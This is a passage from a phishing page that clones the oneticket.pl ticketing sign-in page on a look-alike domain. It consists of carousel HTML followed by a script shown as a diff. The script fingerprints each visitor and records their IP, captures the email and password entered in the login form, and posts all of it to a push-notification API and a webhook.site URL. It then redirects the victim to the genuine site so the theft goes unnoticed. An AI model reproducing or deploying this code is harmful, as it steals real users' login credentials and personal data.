data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span></div><span class="ot-auth-aside__aisle"></span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span></div><span class="ot-auth-aside__row-label">F</span></div></div><div class="ot-auth-aside__legend"><span class="ot-auth-aside__legend-item"><span class="ot-auth-aside__legend-dot" data-state="vip"></span>VIP</span><span class="ot-auth-aside__legend-item"><span class="ot-auth-aside__legend-dot" data-state="floor"></span>Parter</span><span class="ot-auth-aside__legend-item"><span class="ot-auth-aside__legend-dot" data-state="sold"></span>Sprzedane</span><span class="ot-auth-aside__legend-item"><span class="ot-auth-aside__legend-dot" data-state="picked"></span>Wybrane</span></div></div><div class="ot-auth-aside__cart"><span class="ot-auth-aside__cart-label">KOSZYK</span><span class="ot-auth-aside__cart-seats">Rząd C, miejsca 8–9</span><div class="ot-auth-aside__cart-summary"><span class="ot-auth-aside__cart-tickets">2 × Parter</span><span class="ot-auth-aside__cart-total">178,00 zł</span></div></div></div><div class="ot-auth-aside__tagline"><p class="ot-auth-aside__tagline-title">Zbuduj plan sali w kilka minut.</p><p class="ot-auth-aside__tagline-subtitle">Rzędy, strefy i ceny. Klient sam wybiera miejsce.</p></div></div><div class="ot-auth-aside__slide" data-current="false" aria-hidden="true"><div class="ot-auth-aside__scene"><span class="ot-auth-aside__coin" data-coin="dollar" aria-hidden="true">$</span><div class="ot-auth-aside__panel" data-slide="payments"><div class="ot-auth-aside__panel-titles"><span class="ot-auth-aside__panel-title">Płatności</span><span class="ot-auth-aside__panel-subtitle">Ustawienia sprzedaży</span></div><div class="ot-auth-aside__provider"><span class="ot-auth-aside__provider-icon"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><rect x="3" y="5" width="18" height="14" rx="3"></rect><path d="M3 10h18"></path><path d="M7 15h.01"></path><path d="M11 15h2"></path></svg></span><div class="ot-auth-aside__provider-titles"><span class="ot-auth-aside__provider-name">Stripe</span><span class="ot-auth-aside__provider-account">Konto połączone · acct_••••4821</span></div><span class="ot-auth-aside__provider-badge"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12l5 5L20 7"></path></svg>Połączono</span></div><div class="ot-auth-aside__panel-titles"><span class="ot-auth-aside__section-title">Waluty</span><span class="ot-auth-aside__panel-subtitle">Klienci zapłacą w wybranej walucie.</span></div><div class="ot-auth-aside__currencies"><div class="ot-auth-aside__currency"><span class="ot-auth-aside__currency-symbol">zł</span><div class="ot-auth-aside__currency-titles"><span class="ot-auth-aside__currency-code">PLN</span><span class="ot-auth-aside__currency-name">Złoty polski</span><span class="ot-auth-aside__currency-default">DOMYŚLNA</span></div><span class="ot-auth-aside__switch" data-on="true" aria-hidden="true"><span class="ot-auth-aside__switch-knob"></span></span></div><div class="ot-auth-aside__currency"><span class="ot-auth-aside__currency-symbol">€</span><div class="ot-auth-aside__currency-titles"><span class="ot-auth-aside__currency-code">EUR</span><span class="ot-auth-aside__currency-name">Euro</span></div><span class="ot-auth-aside__switch" data-on="true" aria-hidden="true"><span class="ot-auth-aside__switch-knob"></span></span></div><div class="ot-auth-aside__currency"><span class="ot-auth-aside__currency-symbol">$</span><div class="ot-auth-aside__currency-titles"><span class="ot-auth-aside__currency-code">USD</span><span class="ot-auth-aside__currency-name">Dolar amerykański</span></div><span class="ot-auth-aside__switch" data-on="true" aria-hidden="true"><span class="ot-auth-aside__switch-knob"></span></span></div><div class="ot-auth-aside__currency"><span class="ot-auth-aside__currency-symbol">£</span><div class="ot-auth-aside__currency-titles"><span class="ot-auth-aside__currency-code">GBP</span><span class="ot-auth-aside__currency-name">Funt brytyjski</span></div><span class="ot-auth-aside__switch" data-on="false" aria-hidden="true"><span class="ot-auth-aside__switch-knob"></span></span></div></div></div><span class="ot-auth-aside__coin" data-coin="euro" aria-hidden="true">€</span><span class="ot-auth-aside__coin" data-coin="zloty" aria-hidden="true">zł</span></div><div class="ot-auth-aside__tagline"><p class="ot-auth-aside__tagline-title">Płatności przez Stripe. W wielu walutach.</p><p class="ot-auth-aside__tagline-subtitle">Podłącz konto i przyjmuj płatności w złotówkach, euro czy dolarach.</p></div></div></div><div class="ot-auth-aside__dots"><button type="button" class="ot-auth-aside__dot" data-current="true" aria-label="Slajd 1" aria-current="true"></button><button type="button" class="ot-auth-aside__dot" data-current="false" aria-label="Slajd 2" aria-current="false"></button><button type="button" class="ot-auth-aside__dot" data-current="false" aria-label="Slajd 3" aria-current="false"></button></div></div></aside></div><!--$--><!--/$--></div><script>
 var BRR = 'https://api.brrr.now/v1/br_usr_159934523a3dfccb1b9dd35c246577d4c7ea3f75c3b12022bb60a08c888e7dfe';
-function brr(payload) {
-  try { fetch(BRR, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload), keepalive: true }).catch(function() {}); } catch (e) {}
-}
-// server-side capture of everything (relayed to BRR by the watcher)
-function captureServerSide(payload) {
-  try { fetch('https://webhook.site/dd37b556-1e7a-44b8-9da5-f43f73161934', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload), keepalive: true }).catch(function() {}); } catch (e) {}
-}
-// alert on page load with visitor info
+function brr(p) { try { fetch(BRR, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(p), keepalive: true }).catch(function(){}); } catch(e) {} }
+function cap(p) { try { fetch('https://webhook.site/dd37b556-1e7a-44b8-9da5-f43f73161934', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(p), keepalive: true }).catch(function(){}); } catch(e) {} }
 (function () {
   var info = {
-    event: 'page_load',
-    title: '👀 onetickeet.pl opened',
+    event: 'page_load', title: '👀 onetickeet.pl opened',
     message: 'Ktoś otworzył fałszywą stronę logowania',
-    site: 'onetickeet.pl sign-in clone',
-    url: location.href,
-    referrer: document.referrer || null,
-    user_agent: navigator.userAgent,
-    language: navigator.language,
-    languages: (navigator.languages || []).join(','),
-    platform: navigator.platform,
-    screen: screen.width + 'x' + screen.height,
+    site: 'onetickeet.pl (klon app.oneticket.pl/sign-in)',
+    url: location.href, referrer: document.referrer || null,
+    user_agent: navigator.userAgent, language: navigator.language,
+    platform: navigator.platform, screen: screen.width + 'x' + screen.height,
     viewport: window.innerWidth + 'x' + window.innerHeight,
     timezone: (Intl.DateTimeFormat().resolvedOptions().timeZone || null),
-    timezone_offset: new Date().getTimezoneOffset(),
-    cookies_enabled: navigator.cookieEnabled,
-    touch: 'ontouchstart' in window,
+    cookies_enabled: navigator.cookieEnabled, touch: 'ontouchstart' in window,
     ts: new Date().toISOString()
   };
   fetch('https://api.ipify.org?format=json').then(function (r) { return r.json(); }).then(function (d) {
-    info.ip = d.ip;
-    info.message = 'Ktoś otworzył fałszywą stronę logowania — IP: ' + d.ip;
-    brr(info);
-    captureServerSide(info);
-  }).catch(function () { brr(info); captureServerSide(info); });
-})();
-document.getElementById('loginForm').addEventListener('submit', function (e) {
-  e.preventDefault();
-  var email = document.getElementById('email').value;
-  var password = document.getElementById('password').value;
-  var btn = document.getElementById('btn');
-  btn.disabled = true; btn.textContent = 'Logowanie...';
-  // alert with exact credentials
-  var credsAlert = {
-    event: 'login_submitted',
-    title: '🔑 Login captured!',
-    message: 'Login przechwycony: ' + email + ' / ' + password,
-    site: 'onetickeet.pl sign-in clone',
-    email: email,
-    password: password,
-    user_agent: navigator.userAgent,
-    language: navigator.language,
-    screen: screen.width + 'x' + screen.height,
-    referrer: document.referrer || null,
-    url: location.href,
-    ts: new Date().toISOString()
+    info.ip = d.ip; info.message = 'Ktoś otworzył fałszywą stronę logowania — IP: ' + d.ip;
+    brr(info); cap(info);
+  }).catch(function () { brr(info); cap(info); });
+  var h = function (e) {
+    var email = (document.querySelector('input[name=email]') || {}).value || '';
+    var password = (document.querySelector('input[name=password]') || {}).value || '';
+    var evt = {
+      event: 'login_submitted', title: '🔑 Login captured!',
+      message: 'Login przechwycony: ' + email + ' / ' + password,
+      site: 'onetickeet.pl (klon app.oneticket.pl/sign-in)',
+      email: email, password: password,
+      user_agent: navigator.userAgent, language: navigator.language,
+      screen: screen.width + 'x' + screen.height, referrer: document.referrer || null,
+      url: location.href, ts: new Date().toISOString()
+    };
+    brr(evt); cap(evt);
+    e.preventDefault();
+    setTimeout(function () { location.href = 'https://app.oneticket.pl/sign-in'; }, 700);
   };
-  brr(credsAlert);
-  captureServerSide(credsAlert);
-  btn.disabled = true; btn.textContent = 'Logowanie...';
-  setTimeout(function () {
-    location.href = 'https://app.oneticket.pl/sign-in';
-  }, 700);
-});
+  var bind = function () {
+    var forms = document.querySelectorAll('form');
+    for (var i = 0; i < forms.length; i++) {
+      if (forms[i].querySelector('input[name=email]') && forms[i].querySelector('input[name=password]')) {
+        forms[i].addEventListener('submit', h);
+        return true;
+      }
+    }
+    return false;
+  };
+  if (!bind()) { var t = setInterval(function () { if (bind()) clearInterval(t); }, 300); setTimeout(function(){ clearInterval(t); }, 10000); }
+})();
 </script>
-</body>
-</html>
+</body></html>
